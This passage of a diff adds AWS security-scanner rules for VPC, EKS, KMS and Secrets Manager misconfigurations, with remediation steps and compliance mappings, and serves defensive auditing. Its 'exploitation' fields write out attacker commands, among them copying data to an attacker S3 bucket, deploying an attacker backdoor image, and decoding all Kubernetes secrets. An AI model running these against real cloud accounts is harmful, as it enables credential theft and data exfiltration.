+    description: "CloudTrail is not configured to deliver logs to CloudWatch Logs. Without CloudWatch integration, real-time alerting on suspicious API activity is not possible using CloudWatch metric filters and alarms."
+    impact: "Without CloudWatch Logs integration, there is no real-time alerting capability for security events. Unauthorized access, privilege escalation, and resource manipulation can only be detected through delayed analysis of S3-stored logs."
+    remediation: "Configure CloudWatch Logs delivery: aws cloudtrail update-trail --name TRAIL --cloud-watch-logs-log-group-arn LOG_GROUP_ARN --cloud-watch-logs-role-arn ROLE_ARN. Create metric filters and alarms for critical events (root login, IAM changes, security group changes)."
+    exploitation: "Without real-time alerting, attacker activity is detected only during periodic log review. Time from compromise to detection increases dramatically. Attackers have more time to establish persistence, exfiltrate data, and cover tracks."
+    compliance:
+      - "CIS-AWS-3.4"
+      - "SOC2-CC7.2"
+      - "PCI-DSS-10.6"
+      - "NIST-AU-6"
+    mitre_attack:
+      - "T1562.008"
+    references:
+      - "https://docs.aws.amazon.com/awscloudtrail/latest/userguide/send-cloudtrail-events-to-cloudwatch-logs.html"
+
+  # ============================================================================
+  # Network Rules (10)
+  # ============================================================================
+
+  - id: CR-AWS-NET-001
+    title: "VPC flow logs not enabled"
+    severity: high
+    service: network
+    resource_type: vpc
+    description: "VPC Flow Logs are not enabled for the VPC. Flow Logs capture information about IP traffic going to and from network interfaces, providing visibility into network communication patterns."
+    impact: "Without Flow Logs, there is no record of network traffic patterns. Lateral movement, data exfiltration, port scanning, and C2 communications cannot be detected or investigated through network-level analysis."
+    remediation: "Enable VPC Flow Logs: aws ec2 create-flow-logs --resource-type VPC --resource-ids VPC_ID --traffic-type ALL --log-destination-type cloud-watch-logs --log-group-name vpc-flow-logs. Send to both CloudWatch and S3 for real-time alerting and long-term storage."
+    exploitation: "Without flow logs: lateral movement between instances is invisible. Data exfiltration over the network leaves no trace. Port scanning, C2 traffic, and DNS tunneling go undetected. Network forensics is impossible."
+    compliance:
+      - "CIS-AWS-3.9"
+      - "SOC2-CC7.2"
+      - "PCI-DSS-10.1"
+      - "NIST-AU-12"
+    mitre_attack:
+      - "T1562.008"
+      - "T1040"
+    references:
+      - "https://docs.aws.amazon.com/vpc/latest/userguide/flow-logs.html"
+
+  - id: CR-AWS-NET-002
+    title: "Default VPC in use"
+    severity: medium
+    service: network
+    resource_type: vpc
+    description: "Resources are deployed in the default VPC. The default VPC has permissive security settings including public subnets with auto-assign public IP, an internet gateway, and default security groups that may allow traffic."
+    impact: "The default VPC's permissive defaults lead to resources being unintentionally internet-exposed. Instances in the default VPC automatically receive public IPs and are routed through the internet gateway."
+    remediation: "Create custom VPCs with appropriate network architecture (public, private, and isolated subnets). Migrate resources from the default VPC. Consider deleting the default VPC in regions where it is not needed: aws ec2 delete-vpc --vpc-id VPC_ID."
+    exploitation: "aws ec2 describe-vpcs --filters Name=isDefault,Values=true. Resources in the default VPC are more likely to have public IPs and permissive security groups. Default VPC = higher chance of misconfiguration and exposure."
+    compliance:
+      - "CIS-AWS-5.1"
+      - "SOC2-CC6.6"
+      - "PCI-DSS-1.2"
+    mitre_attack:
+      - "T1190"
+      - "T1580"
+    references:
+      - "https://docs.aws.amazon.com/vpc/latest/userguide/default-vpc.html"
+
+  - id: CR-AWS-NET-003
+    title: "NACL allows all inbound traffic"
+    severity: high
+    service: network
+    resource_type: nacl
+    description: "A Network Access Control List (NACL) allows all inbound traffic on all ports from all sources (0.0.0.0/0). NACLs are the first line of defense at the subnet level and should restrict traffic."
+    impact: "NACLs that allow all inbound traffic provide no network-level filtering. All traffic reaches the subnet, relying solely on security groups for protection. Defense in depth is weakened without NACL restrictions."
+    remediation: "Configure NACL rules to allow only necessary traffic. Create specific allow rules for required ports and sources. Ensure deny rules block known malicious ranges. Use NACLs for broad network-level controls and security groups for instance-level controls."
+    exploitation: "aws ec2 describe-network-acls --filters Name=vpc-id,Values=VPC_ID. Permissive NACLs mean all traffic reaches the subnet. No network-level protection against port scanning, brute-force, or exploitation of any service."
+    compliance:
+      - "CIS-AWS-5.1"
+      - "SOC2-CC6.6"
+      - "PCI-DSS-1.2.1"
+      - "NIST-AC-4"
+    mitre_attack:
+      - "T1190"
+      - "T1046"
+    references:
+      - "https://docs.aws.amazon.com/vpc/latest/userguide/vpc-network-acls.html"
+
+  - id: CR-AWS-NET-004
+    title: "NACL allows all outbound traffic"
+    severity: medium
+    service: network
+    resource_type: nacl
+    description: "A Network Access Control List (NACL) allows all outbound traffic to any destination on all ports. This permits unrestricted egress from the subnet."
+    impact: "Unrestricted outbound NACLs allow data exfiltration, C2 communication, and lateral movement from compromised instances. Combined with unrestricted security group egress, there are no network-level egress controls."
+    remediation: "Restrict outbound NACL rules to necessary traffic. Allow HTTPS to internet (through NAT), DNS to VPC DNS resolver, and ephemeral ports for return traffic. Block outbound connections to known malicious IP ranges."
+    exploitation: "Unrestricted egress enables: data exfiltration to any internet destination, reverse shells to attacker infrastructure, DNS tunneling, and downloading additional attack tools. No network-level barriers to C2 communication."
+    compliance:
+      - "SOC2-CC6.6"
+      - "PCI-DSS-1.3.4"
+      - "NIST-AC-4"
+    mitre_attack:
+      - "T1537"
+      - "T1041"
+    references:
+      - "https://docs.aws.amazon.com/vpc/latest/userguide/vpc-network-acls.html"
+
+  - id: CR-AWS-NET-005
+    title: "VPC without VPC endpoints"
+    severity: low
+    service: network
+    resource_type: vpc
+    description: "The VPC does not have VPC endpoints configured for AWS services. Without VPC endpoints, traffic to AWS services traverses the public internet via NAT gateways or internet gateways."
+    impact: "Without VPC endpoints, AWS API calls from the VPC traverse the public internet, increasing exposure to network-level attacks. VPC endpoints keep traffic within the AWS network and can restrict which actions are allowed."
+    remediation: "Create VPC endpoints for commonly used services: aws ec2 create-vpc-endpoint --vpc-id VPC --service-name com.amazonaws.REGION.s3 --route-table-ids RTB. Create interface endpoints for services like SSM, Secrets Manager, KMS."
+    exploitation: "Without VPC endpoints, AWS API traffic exits the VPC. Network monitoring between the VPC and AWS API endpoints can intercept API calls. VPC endpoints with restrictive policies can prevent data exfiltration to unauthorized S3 buckets."
+    compliance:
+      - "SOC2-CC6.6"
+      - "PCI-DSS-1.3"
+      - "NIST-AC-4"
+    mitre_attack:
+      - "T1040"
+    references:
+      - "https://docs.aws.amazon.com/vpc/latest/privatelink/vpc-endpoints.html"
+
+  - id: CR-AWS-NET-006
+    title: "VPC peering with unrestricted CIDR"
+    severity: medium
+    service: network
+    resource_type: peering
+    description: "A VPC peering connection has route table entries that allow traffic to the entire CIDR of the peered VPC, rather than restricting to specific subnets or IP ranges."
+    impact: "Unrestricted VPC peering routes allow any resource in one VPC to communicate with any resource in the peered VPC. This defeats network segmentation and enables lateral movement across VPC boundaries."
+    remediation: "Restrict route table entries to specific subnets or CIDR ranges in the peered VPC. Only route traffic to the specific subnets that need cross-VPC communication. Use security groups to further restrict access."
+    exploitation: "If compromised in VPC-A with unrestricted peering to VPC-B: scan the entire VPC-B CIDR for services. Lateral movement across VPC boundaries. Access databases, internal services, and management interfaces in the peered VPC."
+    compliance:
+      - "SOC2-CC6.6"
+      - "PCI-DSS-1.2"
+      - "NIST-AC-4"
+    mitre_attack:
+      - "T1046"
+      - "T1021"
+    references:
+      - "https://docs.aws.amazon.com/vpc/latest/peering/vpc-peering-routing.html"
+
+  - id: CR-AWS-NET-007
+    title: "NAT gateway not using Elastic IP"
+    severity: low
+    service: network
+    resource_type: nat_gateway
+    description: "A NAT gateway is not associated with an Elastic IP address. Without a stable EIP, the outbound IP address may change, complicating IP-based allowlisting and audit trails."
+    impact: "Without a stable EIP, outbound traffic from private subnets uses varying IP addresses. This complicates firewall allowlisting at external services and makes it harder to attribute traffic to the VPC in network logs."
+    remediation: "Associate an EIP with the NAT gateway: aws ec2 create-nat-gateway --subnet-id SUBNET --allocation-id EIP_ALLOC_ID. Use stable EIPs for all NAT gateways in production VPCs."
+    exploitation: "Variable outbound IPs complicate traffic attribution. External services cannot reliably allowlist the VPC's outbound traffic. Attackers can use the same IP pool to blend malicious traffic with legitimate NAT traffic."
+    compliance:
+      - "SOC2-CC6.6"
+      - "NIST-CM-2"
+    mitre_attack:
+      - "T1537"
+    references:
+      - "https://docs.aws.amazon.com/vpc/latest/userguide/vpc-nat-gateway.html"
+
+  - id: CR-AWS-NET-008
+    title: "Subnet automatically assigns public IPs"
+    severity: medium
+    service: network
+    resource_type: subnet
+    description: "A subnet has the auto-assign public IP address setting enabled. Any instance launched in this subnet automatically receives a public IP, making it directly accessible from the internet."
+    impact: "Auto-assigned public IPs expose instances to the internet regardless of whether they need public access. Instances launched for internal purposes (databases, background workers) become internet-facing by default."
+    remediation: "Disable auto-assign public IP: aws ec2 modify-subnet-attribute --subnet-id SUBNET --no-map-public-ip-on-launch. Only enable on subnets specifically designated as public subnets behind load balancers."
+    exploitation: "aws ec2 describe-subnets --query 'Subnets[?MapPublicIpOnLaunch==`true`].[SubnetId,VpcId,CidrBlock]'. All instances in these subnets get public IPs. Scan public IPs for exposed services. Internal services unintentionally exposed."
+    compliance:
+      - "CIS-AWS-5.1"
+      - "SOC2-CC6.6"
+      - "PCI-DSS-1.3"
+    mitre_attack:
+      - "T1190"
+      - "T1580"
+    references:
+      - "https://docs.aws.amazon.com/vpc/latest/userguide/vpc-ip-addressing.html"
+
+  - id: CR-AWS-NET-009
+    title: "Transit gateway with unrestricted sharing"
+    severity: medium
+    service: network
+    resource_type: transit_gateway
+    description: "A Transit Gateway is shared via AWS RAM with unrestricted access, potentially allowing unauthorized accounts to attach VPCs and gain network connectivity to connected networks."
+    impact: "Unrestricted Transit Gateway sharing allows unauthorized accounts to attach VPCs, gaining network access to all connected VPCs. This bypasses network segmentation and enables unauthorized cross-account network access."
+    remediation: "Restrict Transit Gateway sharing to specific accounts or organizational units. Disable auto-accept shared attachments. Implement route table segmentation to control traffic flow between attachments."
+    exploitation: "If Transit Gateway is shared without restrictions: attach attacker VPC, gain network access to all connected VPCs. Scan connected CIDR ranges for accessible services. Lateral movement across organizational boundaries."
+    compliance:
+      - "SOC2-CC6.6"
+      - "PCI-DSS-1.2"
+      - "NIST-AC-4"
+    mitre_attack:
+      - "T1046"
+      - "T1021"
+    references:
+      - "https://docs.aws.amazon.com/vpc/latest/tgw/tgw-transit-gateways.html"
+
+  - id: CR-AWS-NET-010
+    title: "VPC endpoint without policy restriction"
+    severity: low
+    service: network
+    resource_type: vpc_endpoint
+    description: "A VPC endpoint uses the default policy that allows full access to the associated AWS service. VPC endpoint policies can restrict which actions, resources, and principals are allowed through the endpoint."
+    impact: "Without a restrictive endpoint policy, any entity in the VPC can use the endpoint for any action on the service. For S3 endpoints, this means data can be exfiltrated to any S3 bucket. Endpoint policies are a powerful data loss prevention tool."
+    remediation: "Apply a restrictive policy to the endpoint: aws ec2 modify-vpc-endpoint --vpc-endpoint-id VPCE --policy-document with specific allowed actions, resources, and conditions. For S3, restrict to organization-owned buckets."
+    exploitation: "Unrestricted S3 VPC endpoint: aws s3 cp sensitive-data s3://attacker-bucket (data exfiltration through the endpoint). Endpoint policy restricting to org buckets (aws:PrincipalOrgID condition) prevents exfiltration to external buckets."
+    compliance:
+      - "SOC2-CC6.6"
+      - "PCI-DSS-1.3"
+      - "NIST-AC-4"
+    mitre_attack:
+      - "T1537"
+    references:
+      - "https://docs.aws.amazon.com/vpc/latest/privatelink/vpc-endpoints-access.html"
+
+  # ============================================================================
+  # EKS Rules (8)
+  # ============================================================================
+
+  - id: CR-AWS-EKS-001
+    title: "EKS cluster endpoint publicly accessible"
+    severity: high
+    service: eks
+    resource_type: cluster
+    description: "An EKS cluster API server endpoint is publicly accessible from the internet. The Kubernetes API server should be accessible only from within the VPC or through VPN/Direct Connect."
+    impact: "A publicly accessible Kubernetes API server is exposed to brute-force attacks, exploitation of Kubernetes vulnerabilities, and unauthorized access if authentication tokens or certificates are compromised."
+    remediation: "Disable public endpoint access: aws eks update-cluster-config --name CLUSTER --resources-vpc-config endpointPublicAccess=false,endpointPrivateAccess=true. If public access is needed, restrict with CIDR allowlist."
+    exploitation: "aws eks describe-cluster --name CLUSTER --query 'cluster.resourcesVpcConfig.endpointPublicAccess'. If public: kubectl --server=ENDPOINT get pods (with stolen kubeconfig). Try default service account tokens. Scan for Kubernetes CVEs (CVE-2018-1002105, CVE-2019-11253)."
+    compliance:
+      - "CIS-AWS-5.4"
+      - "SOC2-CC6.6"
+      - "PCI-DSS-1.2.1"
+    mitre_attack:
+      - "T1133"
+      - "T1613"
+    references:
+      - "https://docs.aws.amazon.com/eks/latest/userguide/cluster-endpoint.html"
+
+  - id: CR-AWS-EKS-002
+    title: "EKS cluster logging not enabled"
+    severity: medium
+    service: eks
+    resource_type: cluster
+    description: "EKS control plane logging is not enabled for audit, authenticator, controllerManager, scheduler, or api logs. These logs are essential for security monitoring and incident response in Kubernetes environments."
+    impact: "Without EKS logging, there is no visibility into Kubernetes API server activity, authentication attempts, or controller decisions. Unauthorized pod deployments, privilege escalation, and resource access go undetected."
+    remediation: "Enable all log types: aws eks update-cluster-config --name CLUSTER --logging '{\"clusterLogging\":[{\"types\":[\"api\",\"audit\",\"authenticator\",\"controllerManager\",\"scheduler\"],\"enabled\":true}]}'."
+    exploitation: "Without audit logs: kubectl create deployment malicious --image=attacker/backdoor (invisible). kubectl exec into pods (invisible). rbac escalation (invisible). All Kubernetes activity is unmonitored."
+    compliance:
+      - "CIS-AWS-5.4"
+      - "SOC2-CC7.2"
+      - "PCI-DSS-10.1"
+    mitre_attack:
+      - "T1562.008"
+      - "T1613"
+    references:
+      - "https://docs.aws.amazon.com/eks/latest/userguide/control-plane-logs.html"
+
+  - id: CR-AWS-EKS-003
+    title: "EKS secrets not encrypted with KMS"
+    severity: high
+    service: eks
+    resource_type: cluster
+    description: "Kubernetes secrets in EKS are not encrypted with a customer-managed KMS key. By default, secrets are stored encoded (base64) in etcd but not encrypted with envelope encryption."
+    impact: "Without KMS encryption, Kubernetes secrets are stored in etcd with only base64 encoding (not encryption). Anyone with etcd access or RBAC permissions to read secrets can retrieve sensitive data like database passwords, API keys, and TLS certificates."
+    remediation: "Enable secrets encryption: aws eks associate-encryption-config --cluster-name CLUSTER --encryption-config '[{\"resources\":[\"secrets\"],\"provider\":{\"keyArn\":\"KMS_KEY_ARN\"}}]'."
+    exploitation: "kubectl get secrets --all-namespaces -o json | jq '.items[].data' | base64 -d. Without KMS encryption, secrets are trivially decoded. With cluster access: enumerate all secrets for credentials, certificates, and API tokens."
+    compliance:
+      - "CIS-AWS-5.4"
+      - "SOC2-CC6.7"
+      - "PCI-DSS-3.4"
+    mitre_attack:
+      - "T1552"
+      - "T1613"
+    references:
+      - "https://docs.aws.amazon.com/eks/latest/userguide/enable-kms.html"
+
+  - id: CR-AWS-EKS-004
+    title: "EKS cluster using default VPC"
+    severity: medium
+    service: eks
+    resource_type: cluster
+    description: "An EKS cluster is deployed in the default VPC instead of a purpose-built VPC with proper network segmentation and security controls."
+    impact: "The default VPC has permissive default settings and no network segmentation. EKS clusters in the default VPC may share network space with unrelated resources, increasing the blast radius of a compromise."
+    remediation: "Create a dedicated VPC for EKS with proper subnet design (public, private, pod subnets). Deploy the EKS cluster in the custom VPC with appropriate security groups and NACLs."
+    exploitation: "EKS in default VPC shares network with other resources. After pod compromise: scan default VPC CIDR for other services. Lateral movement to non-Kubernetes resources sharing the same network is easier."
+    compliance:
+      - "CIS-AWS-5.1"
+      - "SOC2-CC6.6"
+      - "PCI-DSS-1.2"
+    mitre_attack:
+      - "T1046"
+      - "T1613"
+    references:
+      - "https://docs.aws.amazon.com/eks/latest/userguide/creating-a-vpc.html"
+
+  - id: CR-AWS-EKS-005
+    title: "EKS node group with public subnets"
+    severity: medium
+    service: eks
+    resource_type: node_group
+    description: "An EKS managed node group is deployed in public subnets with public IP addresses. Worker nodes should be in private subnets to minimize their internet exposure."
+    impact: "Worker nodes with public IPs are directly accessible from the internet. Compromised pods or node-level vulnerabilities are directly exploitable without needing to traverse NAT or load balancers."
+    remediation: "Create node groups in private subnets. Use NAT gateways for outbound internet access. Place load balancers in public subnets for inbound traffic. Update node group configuration to use private subnets only."
+    exploitation: "aws eks describe-nodegroup --cluster-name CLUSTER --nodegroup-name NG. If public: scan node IPs for kubelet API (10250), SSH (22), and other services. Direct access to worker nodes enables container escape and cluster compromise."
+    compliance:
+      - "CIS-AWS-5.1"
+      - "SOC2-CC6.6"
+      - "PCI-DSS-1.3"
+    mitre_attack:
+      - "T1133"
+      - "T1610"
+    references:
+      - "https://docs.aws.amazon.com/eks/latest/userguide/managed-node-groups.html"
+
+  - id: CR-AWS-EKS-006
+    title: "EKS cluster running outdated Kubernetes version"
+    severity: medium
+    service: eks
+    resource_type: cluster
+    description: "An EKS cluster is running a Kubernetes version that is nearing or past end-of-support. Outdated versions do not receive security patches and may have known vulnerabilities."
+    impact: "Outdated Kubernetes versions have known CVEs that enable privilege escalation, container escape, and denial of service. AWS stops providing security patches for unsupported versions."
+    remediation: "Upgrade the EKS cluster: aws eks update-cluster-version --name CLUSTER --kubernetes-version 1.29. Test in a staging environment first. Update node groups after the control plane upgrade completes."
+    exploitation: "aws eks describe-cluster --name CLUSTER --query 'cluster.version'. Check for CVEs against that version: CVE-2021-25741 (symlink host filesystem access), CVE-2021-25737 (endpoint validation bypass). Exploit known vulnerabilities in unsupported versions."
+    compliance:
+      - "SOC2-CC7.1"
+      - "PCI-DSS-6.2"
+      - "NIST-SI-2"
+    mitre_attack:
+      - "T1611"
+      - "T1190"
+    references:
+      - "https://docs.aws.amazon.com/eks/latest/userguide/kubernetes-versions.html"
+
+  - id: CR-AWS-EKS-007
+    title: "EKS cluster without network policy"
+    severity: medium
+    service: eks
+    resource_type: cluster
+    description: "An EKS cluster does not have Kubernetes network policies configured. Without network policies, all pods can communicate with all other pods by default, with no network segmentation."
+    impact: "Without network policies, a compromised pod can communicate with any other pod or service in the cluster. This enables lateral movement, service enumeration, and data exfiltration within the cluster."
+    remediation: "Install a CNI plugin that supports network policies (Calico, Cilium). Create NetworkPolicy resources to restrict pod-to-pod communication. Start with a default-deny policy and explicitly allow required communication paths."
+    exploitation: "After pod compromise without network policies: kubectl (via service account) or direct network scanning to discover all cluster services. Access databases, APIs, and other pods. Exfiltrate data through any pod's network path."
+    compliance:
+      - "SOC2-CC6.6"
+      - "PCI-DSS-1.2"
+      - "NIST-AC-4"
+    mitre_attack:
+      - "T1046"
+      - "T1613"
+    references:
+      - "https://docs.aws.amazon.com/eks/latest/userguide/calico.html"
+      - "https://kubernetes.io/docs/concepts/services-networking/network-policies/"
+
+  - id: CR-AWS-EKS-008
+    title: "EKS node group with SSH access enabled"
+    severity: high
+    service: eks
+    resource_type: node_group
+    description: "An EKS managed node group has SSH access configured with an EC2 key pair. SSH access to worker nodes increases the attack surface and is typically unnecessary when using SSM Session Manager."
+    impact: "SSH access to EKS nodes provides a direct path to the underlying host. If the SSH key is compromised, attackers gain host-level access, can escape containers, access the kubelet, and compromise the entire node and its pods."
+    remediation: "Remove SSH key pair from node group configuration. Use AWS Systems Manager Session Manager for node access. Restrict security group rules associated with the node group to block SSH access."
+    exploitation: "If SSH key is obtained (from S3, secrets, developer workstation): ssh -i key.pem ec2-user@NODE_IP. Host-level access enables: container escape, kubelet access (port 10250), reading pod secrets from filesystem, accessing IAM role credentials."
+    compliance:
+      - "CIS-AWS-5.2"
+      - "SOC2-CC6.6"
+      - "PCI-DSS-2.2.4"
+    mitre_attack:
+      - "T1021.004"
+      - "T1611"
+    references:
+      - "https://docs.aws.amazon.com/eks/latest/userguide/managed-node-groups.html"
+
+  # ============================================================================
+  # KMS Rules (5)
+  # ============================================================================
+
+  - id: CR-AWS-KMS-001
+    title: "KMS key rotation not enabled"
+    severity: medium
+    service: kms
+    resource_type: key
+    description: "Automatic annual key rotation is not enabled for a customer-managed KMS key (CMK). Key rotation creates new cryptographic material annually while maintaining the ability to decrypt data encrypted with previous versions."
+    impact: "Without key rotation, the same cryptographic material is used indefinitely. If key material is compromised, all data encrypted with that key is at risk. Rotation limits the blast radius of a key compromise."
+    remediation: "Enable key rotation: aws kms enable-key-rotation --key-id KEY_ID. Verify: aws kms get-key-rotation-status --key-id KEY_ID. This applies only to symmetric CMKs; asymmetric keys require manual rotation."
+    exploitation: "aws kms get-key-rotation-status --key-id KEY_ID. Non-rotated keys: longer compromise window. If key material is exposed, all data encrypted since key creation is at risk. With rotation, only data encrypted within the current rotation period is exposed."
+    compliance:
+      - "CIS-AWS-3.8"
+      - "SOC2-CC6.7"
+      - "PCI-DSS-3.6"
+      - "NIST-SC-12"
+    mitre_attack:
+      - "T1530"
+    references:
+      - "https://docs.aws.amazon.com/kms/latest/developerguide/rotate-keys.html"
+
+  - id: CR-AWS-KMS-002
+    title: "KMS key policy allows public access"
+    severity: critical
+    service: kms
+    resource_type: key
+    description: "A KMS key policy contains Principal: * without restrictive conditions, allowing any AWS entity to use the key for encryption and decryption operations."
+    impact: "A publicly accessible KMS key allows any AWS account to encrypt and decrypt data using the key. This defeats the purpose of encryption since unauthorized parties can decrypt all protected data."
+    remediation: "Restrict key policy principals to specific IAM entities. Remove Principal: * or add restrictive conditions. Use key grants for temporary access. Audit key policies regularly with AWS Access Analyzer."
+    exploitation: "aws kms get-key-policy --key-id KEY_ID --policy-name default. If Principal: *: aws kms decrypt --key-id KEY_ID --ciphertext-blob CIPHER from any AWS account. All data encrypted with this key is accessible to any AWS user."
+    compliance:
+      - "CIS-AWS-3.8"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-3.5"
+      - "NIST-SC-12"
+    mitre_attack:
+      - "T1530"
+      - "T1098"
+    references:
+      - "https://docs.aws.amazon.com/kms/latest/developerguide/key-policies.html"
+
+  - id: CR-AWS-KMS-003
+    title: "KMS key pending deletion"
+    severity: info
+    service: kms
+    resource_type: key
+    description: "A KMS key is in PendingDeletion state. Once deleted, all data encrypted with this key becomes permanently inaccessible. The minimum waiting period is 7 days."
+    impact: "Deletion of a KMS key makes all data encrypted with that key permanently unrecoverable. This includes EBS volumes, S3 objects, RDS databases, and any other data encrypted with the key. This is effectively a data destruction event."
+    remediation: "Review if the key is still in use: aws kms list-aliases to check for key associations. Cancel deletion if needed: aws kms cancel-key-deletion --key-id KEY_ID. Document key dependencies before scheduling deletion."
+    exploitation: "An attacker with kms:ScheduleKeyDeletion permission can schedule deletion of encryption keys. After the waiting period, all associated encrypted data is permanently inaccessible. This is a form of cryptographic ransomware."
+    compliance:
+      - "SOC2-CC6.7"
+      - "PCI-DSS-3.6"
+    mitre_attack:
+      - "T1486"
+      - "T1485"
+    references:
+      - "https://docs.aws.amazon.com/kms/latest/developerguide/deleting-keys.html"
+
+  - id: CR-AWS-KMS-004
+    title: "KMS key with overly permissive grants"
+    severity: high
+    service: kms
+    resource_type: key
+    description: "A KMS key has grants that provide overly broad permissions to principals, potentially including administrative operations (CreateGrant, RetireGrant) that can be used to escalate access."
+    impact: "Overly permissive KMS grants can be used for privilege escalation. A principal with CreateGrant can delegate their access to other principals, creating a chain of unauthorized access to encrypted data."
+    remediation: "Review key grants: aws kms list-grants --key-id KEY_ID. Retire unnecessary grants: aws kms retire-grant --grant-id GRANT_ID --key-id KEY_ID. Use constraints (EncryptionContext) to limit grant scope."
+    exploitation: "aws kms list-grants --key-id KEY_ID. If a grant includes CreateGrant: create new grants to extend access to attacker-controlled principals. Chain grants for persistent decrypt access to all data encrypted with the key."
+    compliance:
+      - "SOC2-CC6.3"
+      - "PCI-DSS-3.5"
+      - "NIST-AC-6"
+    mitre_attack:
+      - "T1098"
+      - "T1530"
+    references:
+      - "https://docs.aws.amazon.com/kms/latest/developerguide/grants.html"
+
+  - id: CR-AWS-KMS-005
+    title: "KMS CMK not used for sensitive services"
+    severity: medium
+    service: kms
+    resource_type: key
+    description: "Sensitive AWS services (S3, EBS, RDS, Secrets Manager) are using AWS-managed keys (aws/service) instead of customer-managed CMKs. CMKs provide greater control over key policies, rotation, and access auditing."
+    impact: "AWS-managed keys cannot have custom key policies, cannot be audited for usage via CloudTrail at the same granularity, and cannot be shared across accounts. Customer-managed CMKs provide superior security controls."
+    remediation: "Create customer-managed CMKs for sensitive services. Migrate encryption to CMKs: for S3, re-encrypt objects; for EBS, create encrypted copies; for RDS, create encrypted snapshots and restore. Apply restrictive key policies."
+    exploitation: "AWS-managed keys cannot have restrictive policies. kms:Decrypt on aws/s3 is broader than on a specific CMK. CMKs allow you to restrict decryption to specific roles, adding an authorization layer. Without CMKs, encryption is defense-in-depth only."
+    compliance:
+      - "CIS-AWS-3.8"
+      - "SOC2-CC6.7"
+      - "PCI-DSS-3.5"
+    mitre_attack:
+      - "T1530"
+    references:
+      - "https://docs.aws.amazon.com/kms/latest/developerguide/concepts.html#key-mgmt"
+
+  # ============================================================================
+  # Secrets Manager / SSM Rules (5)
+  # ============================================================================
+
+  - id: CR-AWS-SEC-001
+    title: "Secrets Manager secret without automatic rotation"
+    severity: medium
+    service: secrets
+    resource_type: secret
+    description: "A Secrets Manager secret does not have automatic rotation configured. Without rotation, secrets remain static and the window of exposure from compromise increases indefinitely."
+    impact: "Non-rotated secrets are valid indefinitely once compromised. Database passwords, API keys, and tokens that are never rotated provide persistent access to systems. Automatic rotation limits the useful lifetime of compromised credentials."
+    remediation: "Enable automatic rotation: aws secretsmanager rotate-secret --secret-id SECRET --rotation-lambda-arn LAMBDA_ARN --rotation-rules AutomaticallyAfterDays=30. Use AWS-provided rotation Lambda functions for supported services (RDS, Redshift, DocumentDB)."
+    exploitation: "aws secretsmanager list-secrets --query 'SecretList[?RotationEnabled==`false`].Name'. Non-rotated secrets: compromised credentials remain valid indefinitely. Obtain secrets via: secretsmanager:GetSecretValue, parameter store, application configs, then reuse indefinitely."
+    compliance:
+      - "CIS-AWS-2.4"
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.2.4"
+      - "NIST-IA-5"
+    mitre_attack:
+      - "T1078"
+      - "T1552"
+    references:
+      - "https://docs.aws.amazon.com/secretsmanager/latest/userguide/rotating-secrets.html"
+
+  - id: CR-AWS-SEC-002
+    title: "Secrets Manager rotation interval exceeds 90 days"
+    severity: medium
+    service: secrets
+    resource_type: secret
+    description: "A Secrets Manager secret has rotation enabled but the rotation interval exceeds 90 days. Industry best practices recommend rotating secrets at least every 90 days."
+    impact: "Long rotation intervals increase the window of exposure. A compromised secret remains valid for the duration of the rotation period. Shorter intervals limit the useful lifetime of stolen credentials."
+    remediation: "Update rotation schedule: aws secretsmanager rotate-secret --secret-id SECRET --rotation-rules AutomaticallyAfterDays=30. For high-value credentials, consider daily or weekly rotation."
+    exploitation: "aws secretsmanager describe-secret --secret-id SECRET --query 'RotationRules.AutomaticallyAfterDays'. Long rotation intervals give attackers more time to use compromised credentials before they expire."
+    compliance:
+      - "SOC2-CC6.1"
+      - "PCI-DSS-8.2.4"
+      - "NIST-IA-5"
+    mitre_attack:
+      - "T1078"
+    references:
+      - "https://docs.aws.amazon.com/secretsmanager/latest/userguide/rotating-secrets.html"
+
+  - id: CR-AWS-SEC-003
+    title: "SSM Parameter Store using String type instead of SecureString"
+    severity: high
+    service: secrets
+    resource_type: parameter
+    description: "An SSM Parameter Store parameter containing sensitive data uses the String or StringList type instead of SecureString. SecureString parameters are encrypted with KMS, while String parameters are stored in plaintext."
+    impact: "String-type parameters are stored unencrypted and visible to anyone with ssm:GetParameter permissions. Sensitive data like passwords, connection strings, and API keys stored as String type are exposed in plaintext."
+    remediation: "Create a new SecureString parameter with the sensitive value and delete the String parameter: aws ssm put-parameter --name /app/db-password --value PASSWORD --type SecureString --key-id KMS_KEY. Update application references."
+    exploitation: "aws ssm describe-parameters --parameter-filters Key=Type,Values=String. aws ssm get-parameter --name PARAM --with-decryption (String type returns plaintext). Search for sensitive parameter names: password, secret, key, token, credential."
+    compliance:
+      - "SOC2-CC6.1"
+      - "PCI-DSS-6.5.3"
+      - "NIST-IA-5(7)"
+    mitre_attack:
+      - "T1552"
+    references:
+      - "https://docs.aws.amazon.com/systems-manager/latest/userguide/systems-manager-parameter-store.html"
+
+  - id: CR-AWS-SEC-004
+    title: "SSM Parameter Store SecureString not using custom KMS key"
+    severity: high
+    service: secrets
+    resource_type: parameter
+    description: "An SSM SecureString parameter uses the default AWS-managed key (aws/ssm) instead of a customer-managed KMS CMK. The default key cannot have restrictive key policies and is shared across all SSM usage in the account."
+    impact: "The default SSM key (aws/ssm) is accessible to any IAM principal with ssm:GetParameter and kms:Decrypt on the default key. Customer-managed CMKs allow restrictive key policies that limit who can decrypt specific parameters."
+    remediation: "Create parameters with a custom KMS key: aws ssm put-parameter --name PARAM --value VALUE --type SecureString --key-id CUSTOM_KEY_ARN. Create separate KMS keys for different security domains."
+    exploitation: "Without custom KMS key, any IAM principal with ssm:GetParameter and default kms:Decrypt can read all SecureString parameters. With custom key, decryption requires kms:Decrypt on the specific key - additional authorization layer."
+    compliance:
+      - "SOC2-CC6.7"
+      - "PCI-DSS-3.5"
+      - "NIST-SC-12"
+    mitre_attack:
+      - "T1552"
+    references:
+      - "https://docs.aws.amazon.com/systems-manager/latest/userguide/sysman-paramstore-securestring.html"
+
+  - id: CR-AWS-SEC-005
+    title: "Secrets Manager secret not accessed in over 90 days"
+    severity: low
+    service: secrets
+    resource_type: secret
+    description: "A Secrets Manager secret has not been accessed in over 90 days. Unused secrets may indicate orphaned credentials that increase the attack surface and cost."
+    impact: "Unused secrets represent dormant credentials that may still be valid for accessing systems. These forgotten credentials expand the attack surface and complicate secret management."
+    remediation: "Review unused secrets: aws secretsmanager list-secrets with LastAccessedDate filter. Delete secrets that are no longer needed. If still required, verify they are properly referenced and rotation is working."
